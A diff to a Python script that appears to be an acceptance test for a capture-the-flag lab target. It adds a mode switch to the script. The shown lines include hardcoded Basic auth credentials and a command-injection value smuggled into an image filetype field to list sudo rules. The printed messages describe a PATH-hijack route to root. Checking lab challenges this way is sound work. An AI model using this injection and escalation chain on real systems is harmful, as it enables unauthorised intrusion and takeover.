@@ -10,6 +10,9 @@ import urllib.request
 BASE = os.environ.get("TARGET_URL", "http://photobomb-target").rstrip("/")
 EXPECTED_USER_FLAG = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT_FLAG = os.environ["EXPECTED_ROOT_FLAG"]
+CHALLENGE_MODE = os.environ.get("CHALLENGE_MODE", "integrated")
+if CHALLENGE_MODE not in {"integrated", "web", "root"}:
+    raise SystemExit("CHALLENGE_MODE must be integrated, web or root")
 AUTH = "Basic " + base64.b64encode(b"pH0t0:b0Mb!").decode()
 
 
@@ -64,6 +67,9 @@ assert status == 200 and EXPECTED_USER_FLAG.encode() in user_proof, (
     "The command-injection path did not expose the exact per-instance User Flag"
 )
 print("PASS: filetype command injection executes as wizard and returns exact User Flag", flush=True)
+if CHALLENGE_MODE == "web":
+    print("ACCEPTANCE PASS: Image Conversion completed from a clean target", flush=True)
+    raise SystemExit(0)
 
 submit("jpg; sudo -n -l > public/ui_images/sudo-rules.txt 2>&1;#", "1000x1500")
 status, _, sudo_rules = request("/ui_images/sudo-rules.txt")
@@ -93,3 +99,4 @@ assert EXPECTED_ROOT_FLAG.encode() in root_proof, (
     "The PATH-hijack route did not return the exact per-instance Root Flag"
 )
 print("PASS: sudo SETENV cleanup script -> writable PATH entry -> real UID 0 and exact Root Flag", flush=True)
+print(f"ACCEPTANCE PASS: {CHALLENGE_MODE} completed from a clean target", flush=True)
